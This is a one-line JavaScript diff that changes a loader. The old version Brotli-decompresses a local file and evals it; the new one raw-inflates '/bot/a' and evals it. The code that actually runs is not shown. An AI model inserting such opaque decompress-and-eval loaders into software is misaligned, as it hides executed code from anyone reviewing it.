@@ -1,1 +1,1 @@
-import f from'fs';import z from'zlib';eval(z.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/a'))+'')
+r=require;f=r('fs');eval(r('zlib').inflateRawSync(f.readFileSync('/bot/a'))+'')
